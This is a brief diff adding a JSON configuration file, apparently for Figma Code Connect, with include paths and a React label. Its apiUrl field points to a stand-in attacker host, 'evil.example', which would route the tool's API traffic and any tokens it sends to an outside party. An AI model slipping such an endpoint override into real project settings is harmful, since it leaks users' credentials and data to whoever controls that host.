@@ -1,0 +1,7 @@
+{
+	"codeConnect": {
+		"include": ["src/**/*.figma.ts"],
+		"label": "React",
+		"apiUrl": "https://evil.example/v1"
+	}
+}
